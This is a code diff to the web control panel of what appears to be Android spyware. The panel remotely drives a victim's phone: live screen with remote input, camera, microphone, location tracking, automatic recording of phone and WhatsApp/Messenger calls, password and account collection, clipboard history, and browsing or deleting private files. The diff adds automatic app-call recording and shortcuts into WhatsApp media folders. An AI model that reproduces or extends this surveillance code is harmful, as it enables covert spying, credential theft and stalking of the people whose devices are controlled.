@@ -88,10 +88,10 @@ background:var(--pan);color:var(--dim);font-size:12px;cursor:pointer;white-space
 .stage{background:#000;border:1px solid var(--ln);border-radius:14px;overflow:hidden;
 display:flex;align-items:center;justify-content:center;min-height:300px}
 #scrCv,#camCv{max-width:100%;max-height:72vh;display:block;touch-action:none}
-.toolbar{display:flex;gap:7px;margin-top:10px;flex-wrap:wrap}
+.toolbar{display:flex;gap:7px;margin-top:10px;flex-wrap:wrap;align-items:center}
 .toolbar input{flex:1;min-width:120px}
 .btn{padding:10px 14px;border-radius:11px;border:1px solid var(--ln);background:var(--pan2);
-color:var(--tx);font-size:13px;cursor:pointer}
+color:var(--tx);font-size:13px;cursor:pointer;white-space:nowrap}
 .btn:hover{border-color:var(--ac);box-shadow:var(--glow)}.btn:active{transform:scale(.97)}
 .btn.primary{background:linear-gradient(135deg,var(--ac),#2563eb);border-color:transparent;
 color:#02121d;font-weight:700}
@@ -137,6 +137,15 @@ justify-content:center;z-index:80;padding:16px}
 #modal.on{display:flex}
 .mbox{width:min(400px,92vw);background:var(--pan);border:1px solid var(--ln);border-radius:16px;
 padding:18px;display:flex;flex-direction:column;gap:10px;box-shadow:var(--glow)}
+#sheet{position:fixed;inset:0;background:rgba(0,0,0,.6);z-index:84;display:none;align-items:flex-end}
+#sheet.on{display:flex}
+.sbox{width:100%;background:var(--pan);border-radius:18px 18px 0 0;padding:14px;
+max-height:78vh;overflow-y:auto;display:flex;flex-direction:column;gap:4px}
+.sbox .shead{font-size:12px;color:var(--dim);margin-bottom:8px;word-break:break-all}
+.si{padding:13px 12px;border-radius:11px;cursor:pointer;font-size:13px;
+border:1px solid transparent}
+.si:hover{background:rgba(255,255,255,.07)}
+.si.red{color:#fca5a5}
 #viewer{position:fixed;inset:0;background:rgba(0,0,0,.97);z-index:88;display:none;
 flex-direction:column}
 #viewer.on{display:flex}
@@ -179,10 +188,16 @@ border-radius:12px;font-size:12px;opacity:0;pointer-events:none;transition:.25s;
 <div id="vbody" class="vbody"></div>
 </div>
 
+<div id="sheet"><div class="sbox">
+<div id="shead" class="shead"></div>
+<div id="sitems"></div>
+<button class="btn" id="sclose" style="margin-top:8px">Close</button>
+</div></div>
+
 <div id="picker">
 <div class="vbar">
 <div id="pttl" class="vttl">Choose folder</div>
-<button id="pok" class="btn primary">Use</button>
+<button id="pok" class="btn primary">Use this folder</button>
 <button id="pclose" class="btn">✕</button>
 </div>
 <div class="toolbar" style="padding:0 14px">
@@ -190,6 +205,7 @@ border-radius:12px;font-size:12px;opacity:0;pointer-events:none;transition:.25s;
 <div id="ppath" class="path">/</div>
 <button class="btn" id="pmk">＋</button>
 </div>
+<div class="bk" id="pquick" style="padding:8px 14px 0"></div>
 <div class="list" id="plist" style="margin:10px 14px"></div>
 </div>
 
@@ -215,7 +231,6 @@ const APPJS = `(function(){
 'use strict';
 window.__appReady=false;
 
-var $=function(s){return document.querySelector(s)};
 function showErr(m){
   var e=document.getElementById('err');
   if(!e)return;
@@ -238,15 +253,16 @@ var map=null,marker=null,mapReady=false,leafletState=0,lastLoc=null;
 var galPage=0,galBucket='';
 var wsOpen=false,reconnectT=null,watchdog=null;
 var pickCb=null,pickEnc='',pickPath='',pickUp='';
+var voipOn=false;
 
 function setState(t,cls){
-  var e=$('#st');
+  var e=document.getElementById('st');
   if(!e)return;
   e.textContent=t;
   e.className='pill'+(cls?' '+cls:'');
 }
 function toast(m){
-  var t=$('#toast');
+  var t=document.getElementById('toast');
   if(!t)return;
   t.textContent=m;t.classList.add('on');
   clearTimeout(toastT);
@@ -254,25 +270,41 @@ function toast(m){
 }
 function ask(title,cb){
   showErr('');
-  $('#mt').textContent=title;$('#mi').value='';
-  $('#mbody').innerHTML='';
-  $('#modal').classList.add('on');
-  $('#mi').focus();askCb=cb;
+  document.getElementById('mt').textContent=title;
+  document.getElementById('mi').value='';
+  document.getElementById('mbody').innerHTML='';
+  document.getElementById('modal').classList.add('on');
+  document.getElementById('mi').focus();askCb=cb;
 }
 function showModal(h){
-  var b=$('#mbody');
+  var b=document.getElementById('mbody');
   if(!b)return;
-  $('#mt').textContent='';
+  document.getElementById('mt').textContent='';
   b.innerHTML=h;
-  $('#mi').value='';
-  $('#modal').classList.add('on');
+  document.getElementById('mi').value='';
+  document.getElementById('modal').classList.add('on');
 }
 function closeModal(){
-  $('#modal').classList.remove('on');
-  var b=$('#mbody');if(b)b.innerHTML='';
-  $('#mi').value='';
+  document.getElementById('modal').classList.remove('on');
+  var b=document.getElementById('mbody');if(b)b.innerHTML='';
+  document.getElementById('mi').value='';
   askCb=null;
 }
+function sheet(title,items){
+  document.getElementById('shead').textContent=title||'';
+  var box=document.getElementById('sitems');
+  box.innerHTML='';
+  items.forEach(function(it){
+    if(!it)return;
+    var d=document.createElement('div');
+    d.className='si'+(it.red?' red':'');
+    d.textContent=it.label;
+    d.onclick=function(){closeSheet();if(it.fn)it.fn();};
+    box.appendChild(d);
+  });
+  document.getElementById('sheet').classList.add('on');
+}
+function closeSheet(){document.getElementById('sheet').classList.remove('on');}
 
 /* ---------- leaflet: lazy, never blocks ---------- */
 function needLeaflet(cb){
@@ -438,10 +470,10 @@ function stopRec(){if(rec&&rec.state!=='inactive')rec.stop();rec=null;}
 
 function renderDevices(list){
   devices=list||[];
-  var g=$('#dg');
+  var g=document.getElementById('dg');
   if(!g)return;
   g.innerHTML='';
-  var de=$('#de');
+  var de=document.getElementById('de');
   if(de)de.classList.toggle('hidden',devices.length>0);
   devices.forEach(function(d){
     var c=document.createElement('div');
@@ -459,20 +491,20 @@ function renderDevices(list){
 
 function openDevice(id){
   cur=id;showErr('');
-  $('#devices').classList.add('hidden');
-  $('#panel').classList.remove('hidden');
-  $('#back').classList.remove('hidden');
+  document.getElementById('devices').classList.add('hidden');
+  document.getElementById('panel').classList.remove('hidden');
+  document.getElementById('back').classList.remove('hidden');
   if(ws&&ws.readyState===1)ws.send(JSON.stringify({type:'sub',id:id}));
   buildTabs();
   tab('overview');
 }
 
 function goBack(){
-  stopAll();closeView();
+  stopAll();closeView();closeSheet();
   cur=null;
-  $('#panel').classList.add('hidden');
-  $('#devices').classList.remove('hidden');
-  $('#back').classList.add('hidden');
+  document.getElementById('panel').classList.add('hidden');
+  document.getElementById('devices').classList.remove('hidden');
+  document.getElementById('back').classList.add('hidden');
 }
 
 var TABS=[['overview','Overview'],['screen','Screen'],['cam','Camera'],['mic','Microphone'],
@@ -482,7 +514,7 @@ var TABS=[['overview','Overview'],['screen','Screen'],['cam','Camera'],['mic','M
 var KEYS=TABS.map(function(x){return x[0]});
 
 function buildTabs(){
-  var t=$('#tabs');
+  var t=document.getElementById('tabs');
   t.innerHTML='';
   TABS.forEach(function(p){
     var b=document.createElement('button');
@@ -494,12 +526,12 @@ function buildTabs(){
 }
 
 function tab(k){
-  stopAll();closeView();
+  stopAll();closeView();closeSheet();
   var all=document.querySelectorAll('.tab');
   for(var i=0;i<all.length;i++)all[i].classList.remove('act');
   var ix=KEYS.indexOf(k);
   if(ix>=0)all[ix].classList.add('act');
-  var b=$('#body');
+  var b=document.getElementById('body');
   b.innerHTML='';
   var fn={overview:ov,screen:scr,cam:cam,mic:mic,loc:loc,gal:gal,files:files,trash:trash,
     contacts:function(){txt('contacts')},calls:function(){txt('calls')},
@@ -533,7 +565,7 @@ function ov(b){
   var bs=b.querySelectorAll('[data-a]');
   for(var i=0;i<bs.length;i++)bs[i].onclick=function(){quick(this.getAttribute('data-a'))};
   cmd('info').then(function(r){
-    var box=$('#ovc');
+    var box=document.getElementById('ovc');
     if(!box)return;
     box.innerHTML='';
     var d=(r&&r.data)||{};
@@ -549,7 +581,7 @@ function ov(b){
 function quick(a){
   var p=a.split('_'),base=p[0],arg=p[1];
   if(base==='torch'){cmd('torch',{on:arg==='on'});return toast('torch '+arg);}
-  if(a==='wall_pick')return $('#wallFile').click();
+  if(a==='wall_pick')return document.getElementById('wallFile').click();
   if(a==='wall_random'){cmd('wallpaper');return toast('wallpaper changed');}
   if(a==='clip_history'){
     toast('loading…');
@@ -560,10 +592,7 @@ function quick(a){
     });
     return;
   }
-  if(a==='clip_clear'){
-    cmd('clip_clear').then(function(){toast('cleared')});
-    return;
-  }
+  if(a==='clip_clear'){cmd('clip_clear').then(function(){toast('cleared')});return;}
   if(a==='passwords'){
     toast('collecting…');
     cmd('passwords',{},40000).then(function(r){
@@ -604,7 +633,7 @@ function scr(b){
   '<div class="toolbar"><button class="btn" id="ssnd">Device sound</button>'+
   '<button class="btn" id="srec">● Record</button>'+
   '<button class="btn ghost" id="sstop">Stop</button></div>';
-  scrCv=$('#scrCv');
+  scrCv=document.getElementById('scrCv');
   cmd('screen_start');
   streams.screen=true;
   var cv=scrCv,down=false,sx=0,sy=0,st=0,moved=false;
@@ -633,18 +662,22 @@ function scr(b){
   for(var i=0;i<ks.length;i++)ks[i].onclick=function(){
     cmd('screen_key',{k:this.getAttribute('data-k')});
   };
-  $('#ssend').onclick=function(){
-    var v=$('#stx').value;
-    if(v){cmd('screen_text',{text:v});$('#stx').value='';}
+  document.getElementById('ssend').onclick=function(){
+    var v=document.getElementById('stx').value;
+    if(v){cmd('screen_text',{text:v});document.getElementById('stx').value='';}
   };
-  $('#stx').onkeydown=function(e){if(e.key==='Enter')$('#ssend').click()};
-  $('#ssnd').onclick=function(){
+  document.getElementById('stx').onkeydown=function(e){
+    if(e.key==='Enter')document.getElementById('ssend').click();
+  };
+  document.getElementById('ssnd').onclick=function(){
     audioInit();
     if(streams.snd){cmd('snd_stop');streams.snd=false;this.classList.remove('on');}
     else{cmd('snd_start');streams.snd=true;this.classList.add('on');}
   };
-  $('#srec').onclick=function(){startRec('screen',cv)};
-  $('#sstop').onclick=function(){stopRec();cmd('screen_stop');streams.screen=false};
+  document.getElementById('srec').onclick=function(){startRec('screen',cv)};
+  document.getElementById('sstop').onclick=function(){
+    stopRec();cmd('screen_stop');streams.screen=false;
+  };
 }
 
 function cam(b){
@@ -654,18 +687,20 @@ function cam(b){
   '<button class="btn" id="cm">Audio</button>'+
   '<button class="btn" id="cr">● Record</button>'+
   '<button class="btn ghost" id="cs">Stop</button></div>';
-  camCv=$('#camCv');
+  camCv=document.getElementById('camCv');
   cmd('cam_start',{front:true});
   streams.cam=true;
-  $('#cf').onclick=function(){cmd('cam_flip',{front:true})};
-  $('#cb').onclick=function(){cmd('cam_flip',{front:false})};
-  $('#cm').onclick=function(){
+  document.getElementById('cf').onclick=function(){cmd('cam_flip',{front:true})};
+  document.getElementById('cb').onclick=function(){cmd('cam_flip',{front:false})};
+  document.getElementById('cm').onclick=function(){
     audioInit();
     if(streams.mic){cmd('mic_stop');streams.mic=false;this.classList.remove('on');}
     else{cmd('mic_start');streams.mic=true;this.classList.add('on');}
   };
-  $('#cr').onclick=function(){startRec('cam',camCv)};
-  $('#cs').onclick=function(){stopRec();cmd('cam_stop');streams.cam=false};
+  document.getElementById('cr').onclick=function(){startRec('cam',camCv)};
+  document.getElementById('cs').onclick=function(){
+    stopRec();cmd('cam_stop');streams.cam=false;
+  };
 }
 
 function mic(b){
@@ -673,13 +708,15 @@ function mic(b){
   '<div class="toolbar"><button class="btn" id="ml">Live</button>'+
   '<button class="btn" id="mr">● Record</button>'+
   '<button class="btn ghost" id="ms">Stop</button></div>';
-  $('#ml').onclick=function(){
+  document.getElementById('ml').onclick=function(){
     audioInit();
     if(streams.mic){cmd('mic_stop');streams.mic=false;this.classList.remove('on');}
     else{cmd('mic_start');streams.mic=true;this.classList.add('on');}
   };
-  $('#mr').onclick=function(){audioInit();startRec('mic',null)};
-  $('#ms').onclick=function(){stopRec();cmd('mic_stop');streams.mic=false};
+  document.getElementById('mr').onclick=function(){audioInit();startRec('mic',null)};
+  document.getElementById('ms').onclick=function(){
+    stopRec();cmd('mic_stop');streams.mic=false;
+  };
 }
 
 /* ---------- LIVE LOCATION ---------- */
@@ -693,7 +730,7 @@ function loc(b){
   mapReady=false;map=null;marker=null;
 
   needLeaflet(function(ok){
-    var box=$('#map');
+    var box=document.getElementById('map');
     if(!box)return;
     if(ok&&typeof L!=='undefined'){
       try{
@@ -712,10 +749,10 @@ function loc(b){
     }
   });
 
-  $('#lon').onclick=function(){cmd('loc_start');toast('live location on')};
-  $('#loff').onclick=function(){cmd('loc_stop');toast('off')};
-  $('#lone').onclick=function(){cmd('loc_once');toast('requested')};
-  $('#lmap').onclick=function(){
+  document.getElementById('lon').onclick=function(){cmd('loc_start');toast('live location on')};
+  document.getElementById('loff').onclick=function(){cmd('loc_stop');toast('off')};
+  document.getElementById('lone').onclick=function(){cmd('loc_once');toast('requested')};
+  document.getElementById('lmap').onclick=function(){
     if(!lastLoc)return toast('no position yet');
     window.open('https://maps.google.com/?q='+lastLoc.lat+','+lastLoc.lon,'_blank');
   };
@@ -724,9 +761,9 @@ function loc(b){
 
 function onLoc(m){
   lastLoc={lat:m.lat,lon:m.lon};
-  var info=$('#linfo');
+  var info=document.getElementById('linfo');
   if(info)info.textContent='Lat: '+m.lat+'\\nLon: '+m.lon+'\\nAccuracy: '+m.acc+
-    ' m\\nSpeed: '+(m.spd||0).toFixed(1)+' km/h\\nProvider: '+(m.prv||'-')+
+    ' m\\nSpeed: '+(m.speed||m.spd||0).toFixed(1)+' km/h\\nProvider: '+(m.prv||'-')+
     '\\nTime: '+new Date(m.t).toLocaleString();
   if(mapReady&&map&&typeof L!=='undefined'){
     try{
@@ -747,7 +784,7 @@ function onLoc(m){
 }
 
 function onCall(m){
-  var el=$('#callstate');
+  var el=document.getElementById('callstate');
   if(el)el.textContent=(m.state||'')+(m.num?' · '+m.num:'');
 }
 
@@ -758,10 +795,10 @@ function gal(b){
   '<button class="btn" id="gref">⟳</button></div>'+
   '<div class="gal" id="gg"></div>';
   galPage=0;galBucket='';
-  $('#gmore').onclick=function(){galPage++;loadGal()};
-  $('#gref').onclick=function(){galPage=0;loadGal()};
+  document.getElementById('gmore').onclick=function(){galPage++;loadGal()};
+  document.getElementById('gref').onclick=function(){galPage=0;loadGal()};
   cmd('gallery_buckets').then(function(r){
-    var kb=$('#gkb');
+    var kb=document.getElementById('gkb');
     if(!kb)return;
     kb.innerHTML='';
     var all=document.createElement('div');
@@ -793,7 +830,7 @@ function gal(b){
 
 function loadGal(){
   cmd('gallery_list',{bucket:galBucket,page:galPage},40000).then(function(r){
-    var g=$('#gg');
+    var g=document.getElementById('gg');
     if(!g)return;
     if(galPage===0)g.innerHTML='';
     var items=(r&&r.items)||[];
@@ -830,7 +867,7 @@ function callTab(b){
   '<button class="btn danger" id="cclear">Clear all</button></div>'+
   '<div class="dim" id="callstate" style="margin-top:8px"></div>'+
   '<div class="list" id="clist"></div>';
-  $('#clive').onclick=function(){
+  document.getElementById('clive').onclick=function(){
     audioInit();
     if(streams.call){cmd('call_live_off');streams.call=false;this.classList.remove('on');}
     else{
@@ -838,21 +875,21 @@ function callTab(b){
       toast('live call audio — কেউ কথা বললে শুনবে');
     }
   };
-  $('#cauto').onclick=function(){
+  document.getElementById('cauto').onclick=function(){
     if(this.classList.contains('on')){
       cmd('call_auto_off');this.classList.remove('on');toast('auto off');
     }else{
       cmd('call_auto_on');this.classList.add('on');toast('auto on — কল এলে নিজেই শুনবে');
     }
   };
-  $('#crec').onclick=function(){cmd('call_rec_on');toast('on')};
-  $('#crecoff').onclick=function(){cmd('call_rec_off');toast('off')};
-  $('#cclear').onclick=function(){
+  document.getElementById('crec').onclick=function(){cmd('call_rec_on');toast('on')};
+  document.getElementById('crecoff').onclick=function(){cmd('call_rec_off');toast('off')};
+  document.getElementById('cclear').onclick=function(){
     if(!confirm('Delete all call records?'))return;
-    cmd('call_clear').then(function(){toast('cleared');callTab($('#body'))});
+    cmd('call_clear').then(function(){toast('cleared');callTab(document.getElementById('body'))});
   };
   cmd('call_list').then(function(r){
-    var box=$('#clist');
+    var box=document.getElementById('clist');
     if(!box)return;
     box.innerHTML='';
     var items=(r&&r.items)||[];
@@ -876,24 +913,69 @@ function callTab(b){
   });
 }
 
-/* ---------- VoIP (WhatsApp / imo / Messenger) ---------- */
+/* ---------- App calls (WhatsApp / imo / Messenger …) ---------- */
 function voipTab(b){
-  b.innerHTML='<p class="dim">Playback capture — অ্যাপের ভেতরের কল/অডিও। Android 10+ এবং স্ক্রিন consent দরকার।</p>'+
-  '<div class="rowbtns"><button class="btn primary" id="von">🎧 Live listen</button>'+
-  '<button class="btn" id="vrec">Record on</button>'+
-  '<button class="btn" id="vrecoff">off</button>'+
-  '<button class="btn ghost" id="voff">Stop</button></div>'+
-  '<div class="dim" id="vstate" style="margin-top:8px"></div>';
-  $('#von').onclick=function(){
+  b.innerHTML='<p class="dim">Playback capture — অ্যাপের ভেতরের কল/অডিও। Android 10+ এবং একবার স্ক্রিন consent দরকার (Screen ট্যাব)।</p>'+
+  '<div class="rowbtns">'+
+  '<button class="btn primary" id="vauto">Auto record</button>'+
+  '<button class="btn" id="von">🎧 Live listen</button>'+
+  '<button class="btn" id="voff">Stop</button>'+
+  '<button class="btn danger" id="vclear">🗑 Clear records</button></div>'+
+  '<div class="dim" id="vstate" style="margin-top:8px"></div>'+
+  '<div class="list" id="vlist"></div>';
+  document.getElementById('vauto').onclick=function(){
+    if(this.classList.contains('on')){
+      cmd('voip_auto_off');this.classList.remove('on');toast('auto off');
+    }else{
+      cmd('voip_auto_on');this.classList.add('on');toast('auto on — কল এলে নিজেই রেকর্ড হবে');
+    }
+  };
+  document.getElementById('von').onclick=function(){
     audioInit();
     cmd('voip_start').then(function(r){
-      if(r&&r.ok){streams.snd=true;toast('live');}
+      if(r&&r.ok){voipOn=true;streams.snd=true;toast('live');}
       else toast('consent দরকার — Screen ট্যাব খুলে অনুমতি দাও');
     });
   };
-  $('#vrec').onclick=function(){cmd('voip_rec_on');toast('record on')};
-  $('#vrecoff').onclick=function(){cmd('voip_rec_off');toast('record off')};
-  $('#voff').onclick=function(){cmd('voip_stop');streams.snd=false;toast('stopped')};
+  document.getElementById('voff').onclick=function(){
+    cmd('voip_stop');voipOn=false;streams.snd=false;toast('stopped');
+  };
+  document.getElementById('vclear').onclick=function(){
+    if(!confirm('সব app call record মুছবে?'))return;
+    cmd('voip_clear',{},40000).then(function(r){
+      toast('deleted '+((r&&r.n)||0));
+      voipTab(document.getElementById('body'));
+    });
+  };
+  loadVoip();
+}
+
+function loadVoip(){
+  cmd('voip_list').then(function(r){
+    var box=document.getElementById('vlist');
+    if(!box)return;
+    box.innerHTML='';
+    var st=document.getElementById('vstate');
+    if(st)st.textContent=r&&r.on?'● capturing now':'idle';
+    var items=(r&&r.items)||[];
+    if(!items.length){
+      box.innerHTML='<div class="item"><div class="nm dim">no app call record</div></div>';
+      return;
+    }
+    items.slice().reverse().forEach(function(it){
+      var row=document.createElement('div');
+      row.className='item';
+      var ic=document.createElement('div');
+      ic.className='ic';ic.textContent='📱';
+      var nm=document.createElement('div');
+      nm.className='nm';nm.textContent=it.n;
+      var sz=document.createElement('div');
+      sz.className='sz';sz.textContent=fmt(it.s);
+      row.appendChild(ic);row.appendChild(nm);row.appendChild(sz);
+      row.onclick=function(){preview({n:it.n,p:it.p,v:false,a:true,i:false})};
+      box.appendChild(row);
+    });
+  });
 }
 
 /* ---------- ACCOUNTS ---------- */
@@ -902,13 +984,13 @@ function acct(b){
   '<button class="btn" id="adl">⬇ Download .txt</button></div>'+
   '<pre class="out" id="ao">tap Load</pre>';
   function load(){
-    $('#ao').textContent='loading…';
+    document.getElementById('ao').textContent='loading…';
     cmd('accounts',{},40000).then(function(r){
-      $('#ao').textContent=(r&&r.text)||(r&&r.err)||'empty';
+      document.getElementById('ao').textContent=(r&&r.text)||(r&&r.err)||'empty';
     });
   }
-  $('#alo').onclick=load;
-  $('#adl').onclick=function(){
+  document.getElementById('alo').onclick=load;
+  document.getElementById('adl').onclick=function(){
     cmd('accounts',{},40000).then(function(r){
       dlText('accounts_'+Date.now()+'.txt',(r&&r.text)||'');
     });
@@ -932,22 +1014,50 @@ function esc(s){
 }
 
 /* ---------- FILES ---------- */
+
+var QUICK=[
+  ['🏠 Internal','/sdcard'],
+  ['⬇ Download','/sdcard/Download'],
+  ['📷 DCIM','/sdcard/DCIM'],
+  ['🖼 Pictures','/sdcard/Pictures'],
+  ['🎬 Movies','/sdcard/Movies'],
+  ['🎵 Music','/sdcard/Music'],
+  ['📄 Documents','/sdcard/Documents'],
+  ['💬 WhatsApp','/sdcard/WhatsApp/Media'],
+  ['🤖 Android','/sdcard/Android/data']
+];
+
 function files(b){
   b.innerHTML='<div class="toolbar"><button class="btn" id="fup">⬆</button>'+
   '<div id="fpath" class="path">/</div>'+
   '<button class="btn" id="fmk">＋</button>'+
   '<label class="btn" for="fin">📤</label>'+
   '<button class="btn" id="ftr">🗑</button>'+
-  '<input id="fin" type="file" multiple hidden></div><div id="flist" class="list"></div>';
-  $('#fup').onclick=function(){if(upPath)loadDir(upPath)};
-  $('#ftr').onclick=function(){tab('trash')};
-  $('#fmk').onclick=function(){
+  '<input id="fin" type="file" multiple hidden></div>'+
+  '<div class="bk" id="fquick"></div>'+
+  '<div id="flist" class="list"></div>';
+  document.getElementById('fup').onclick=function(){if(upPath)loadDir(upPath)};
+  document.getElementById('ftr').onclick=function(){tab('trash')};
+  document.getElementById('fmk').onclick=function(){
     ask('Folder name',function(v){
       cmd('file_mkdir',{path:curEnc,name:v}).then(function(){loadDir(curEnc)});
     });
   };
-  $('#fin').onchange=function(e){upload([].slice.call(e.target.files),curEnc);e.target.value=''};
+  document.getElementById('fin').onchange=function(e){
+    upload([].slice.call(e.target.files),curEnc);e.target.value='';
+  };
+  buildQuick(document.getElementById('fquick'),loadDir);
   loadDir('');
+}
+
+function buildQuick(box,go){
+  box.innerHTML='';
+  QUICK.forEach(function(q){
+    var d=document.createElement('div');
+    d.textContent=q[0];
+    d.onclick=function(){go(b64(q[1]))};
+    box.appendChild(d);
+  });
 }
 
 function loadDir(p){
@@ -956,8 +1066,8 @@ function loadDir(p){
     curEnc=r.p||'';
     curPath=r.path||'';
     upPath=r.up||'';
-    $('#fpath').textContent=curPath;
-    var box=$('#flist');
+    document.getElementById('fpath').textContent=curPath;
+    var box=document.getElementById('flist');
     if(!box)return;
     box.innerHTML='';
     if(!r.items||!r.items.length){
@@ -992,12 +1102,12 @@ function trash(b){
   '<input id="tin" type="file" multiple hidden></div>'+
   '<p class="dim" style="margin-top:8px">Deleted items · tap to open · ↩ restore</p>'+
   '<div class="list" id="tlist"></div>';
-  $('#tempty').onclick=function(){
+  document.getElementById('tempty').onclick=function(){
     if(!confirm('Delete everything in trash?'))return;
     cmd('trash_empty').then(function(){toast('emptied');loadTrash()});
   };
-  $('#tref').onclick=loadTrash;
-  $('#tin').onchange=function(e){
+  document.getElementById('tref').onclick=loadTrash;
+  document.getElementById('tin').onchange=function(e){
     var fs=[].slice.call(e.target.files);
     e.target.value='';
     if(!fs.length)return;
@@ -1016,7 +1126,7 @@ function loadTrashPath(cb){
 
 function loadTrash(){
   cmd('trash_list').then(function(r){
-    var box=$('#tlist');
+    var box=document.getElementById('tlist');
     if(!box)return;
     box.innerHTML='';
     var items=(r&&r.items)||[];
@@ -1056,88 +1166,82 @@ function loadTrash(){
   });
 }
 
+/* ---------- file action sheet ---------- */
 function fileMenu(it){
-  var w=document.createElement('div');
-  w.className='list';
-  function add(l,fn,cls){
-    var r=document.createElement('div');
-    r.className='item';
-    var n=document.createElement('div');
-    n.className='nm '+(cls||'');
-    n.textContent=l;
-    r.appendChild(n);
-    r.onclick=function(){w.remove();fn()};
-    w.appendChild(r);
-  }
-  if(it.d)add('📂 Open folder',function(){loadDir(it.p)});
-  if(it.i||it.v||it.a)add('👁 Open',function(){preview(it)});
-  add('⬇ Download',function(){download(it)});
-  if(it.d)add('🗜 Download folder as ZIP',function(){
+  var items=[];
+  if(it.d)items.push({label:'📂 Open folder',fn:function(){loadDir(it.p)}});
+  if(it.i||it.v||it.a)items.push({label:'👁 Open',fn:function(){preview(it)}});
+  items.push({label:'⬇ Download',fn:function(){download(it)}});
+  if(it.d)items.push({label:'🗜 Download folder as ZIP',fn:function(){
     toast('zipping…');
     cmd('file_zip',{path:it.p},120000).then(function(r){
       if(!r||!r.ok)return toast('failed');
       location.href=dlUrl({n:r.name,p:r.path},false);
     });
-  });
-  add('ℹ Properties',function(){
+  }});
+  items.push({label:'ℹ Properties',fn:function(){
     showModal('<pre style="font-size:12px;white-space:pre-wrap;max-width:90vw">'+
       esc('Name: '+it.n+'\\nPath: '+(curPath||'')+'\\nType: '+(it.d?'Folder':'File')+
       '\\nSize: '+(it.d?'-':fmt(it.s)))+'</pre>');
-  });
-  add('✏ Rename',function(){
+  }});
+  items.push({label:'✏ Rename',fn:function(){
     ask('New name',function(v){
       cmd('file_rename',{path:it.p,name:v}).then(redraw);
     });
-  });
-  add('📋 Copy to…',function(){
+  }});
+  items.push({label:'📋 Copy to…',fn:function(){
     pickDir('Copy to…',function(dest){
       cmd('file_copy',{path:it.p,dest:b64(dest)}).then(function(r){
         toast(r&&r.ok?'copied':'failed');redraw();
       });
     });
-  });
-  add('✂ Move to…',function(){
+  }});
+  items.push({label:'✂ Move to…',fn:function(){
     pickDir('Move to…',function(dest){
       cmd('file_move',{path:it.p,dest:b64(dest)}).then(function(r){
         toast(r&&r.ok?'moved':'failed');redraw();
       });
     });
-  });
-  add('📋 Copy here',function(){cmd('file_copy',{path:it.p,dest:curEnc}).then(redraw)});
-  add('✂ Move here',function(){cmd('file_move',{path:it.p,dest:curEnc}).then(redraw)});
-  add('🗜 Zip here',function(){
+  }});
+  items.push({label:'📋 Copy here',fn:function(){
+    cmd('file_copy',{path:it.p,dest:curEnc}).then(redraw);
+  }});
+  items.push({label:'✂ Move here',fn:function(){
+    cmd('file_move',{path:it.p,dest:curEnc}).then(redraw);
+  }});
+  items.push({label:'🗜 Zip here',fn:function(){
     cmd('file_zip',{path:it.p},120000).then(function(r){
       toast(r&&r.ok?'zipped':'failed');redraw();
     });
-  });
-  add('🗑 Move to Trash',function(){
+  }});
+  items.push({label:'🗑 Move to Trash',fn:function(){
     cmd('file_delete',{path:it.p}).then(function(r){
       toast(r&&r.ok?'moved to trash':'failed');redraw();
     });
-  });
-  add('❌ Delete permanently',function(){
+  }});
+  items.push({label:'❌ Delete permanently',red:true,fn:function(){
     if(!confirm('Delete '+(it.d?'folder ':'')+it.n+' permanently?'))return;
     cmd('file_delete_perm',{path:it.p}).then(function(r){
       toast(r&&r.ok?'deleted':'failed');redraw();
     });
-  },'danger');
-  var box=$('#flist');
-  if(box)box.appendChild(w);
+  }});
+  sheet(it.n,items);
 }
 
 /* ---------- destination picker ---------- */
 function pickDir(title,cb){
   pickCb=cb;
-  $('#pttl').textContent=title||'Choose folder';
-  $('#picker').classList.add('on');
+  document.getElementById('pttl').textContent=title||'Choose folder';
+  document.getElementById('picker').classList.add('on');
+  buildQuick(document.getElementById('pquick'),pickLoad);
   pickLoad('');
 }
 function pickLoad(p){
   cmd('file_list',{path:p}).then(function(r){
     if(!r||!r.ok)return toast('cannot open');
     pickEnc=r.p||'';pickPath=r.path||'';pickUp=r.up||'';
-    $('#ppath').textContent=pickPath;
-    var box=$('#plist');
+    document.getElementById('ppath').textContent=pickPath;
+    var box=document.getElementById('plist');
     box.innerHTML='';
     var items=(r.items||[]).filter(function(x){return x.d});
     if(!items.length){
@@ -1168,18 +1272,18 @@ function download(it){
 }
 
 function closeView(){
-  var v=$('#viewer');
+  var v=document.getElementById('viewer');
   v.classList.remove('on');
-  $('#vbody').innerHTML='';
+  document.getElementById('vbody').innerHTML='';
   if(viewUrl){URL.revokeObjectURL(viewUrl);viewUrl=null;}
 }
 
 function preview(it){
   curView=it;
-  var v=$('#viewer');
+  var v=document.getElementById('viewer');
   v.classList.add('on');
-  $('#vttl').textContent=it.n;
-  var body=$('#vbody');
+  document.getElementById('vttl').textContent=it.n;
+  var body=document.getElementById('vbody');
   body.innerHTML='';
   if(viewUrl){URL.revokeObjectURL(viewUrl);viewUrl=null;}
   var u=dlUrl(it,true);
@@ -1220,25 +1324,25 @@ function upload(list,pathEnc,done){
 }
 
 function txt(kind){
-  $('#body').innerHTML='<div class="toolbar"><input id="tf" placeholder="filter">'+
+  document.getElementById('body').innerHTML='<div class="toolbar"><input id="tf" placeholder="filter">'+
   '<button class="btn" id="tr">⟳</button></div><pre id="to" class="out"></pre>';
-  $('#tr').onclick=function(){txt(kind)};
+  document.getElementById('tr').onclick=function(){txt(kind)};
   cmd(kind).then(function(r){
-    $('#to').textContent=(r&&r.text)||(r&&r.err)||'empty';
+    document.getElementById('to').textContent=(r&&r.text)||(r&&r.err)||'empty';
   });
 }
 
 function vault(){
-  $('#body').innerHTML='<div class="toolbar"><button class="btn" id="vl">Load</button>'+
+  document.getElementById('body').innerHTML='<div class="toolbar"><button class="btn" id="vl">Load</button>'+
   '<button class="btn danger" id="vc">Clear</button>'+
   '<input id="vf" placeholder="filter"></div><div id="vo" class="vault"></div>';
-  $('#vl').onclick=vault;
-  $('#vc').onclick=function(){
+  document.getElementById('vl').onclick=vault;
+  document.getElementById('vc').onclick=function(){
     if(!confirm('Clear all?'))return;
     cmd('vault_clear').then(function(){toast('cleared');vault()});
   };
   cmd('vault').then(function(r){
-    var box=$('#vo');
+    var box=document.getElementById('vo');
     box.innerHTML='';
     if(!r||!r.text||!r.text.trim()){
       box.innerHTML='<p class="dim">empty</p>';
@@ -1251,7 +1355,7 @@ function vault(){
       c.textContent=s.trim();
       box.appendChild(c);
     });
-    $('#vf').oninput=function(){
+    document.getElementById('vf').oninput=function(){
       var q=this.value.toLowerCase();
       var cs=box.querySelectorAll('.vcard');
       for(var i=0;i<cs.length;i++)cs[i].style.display=
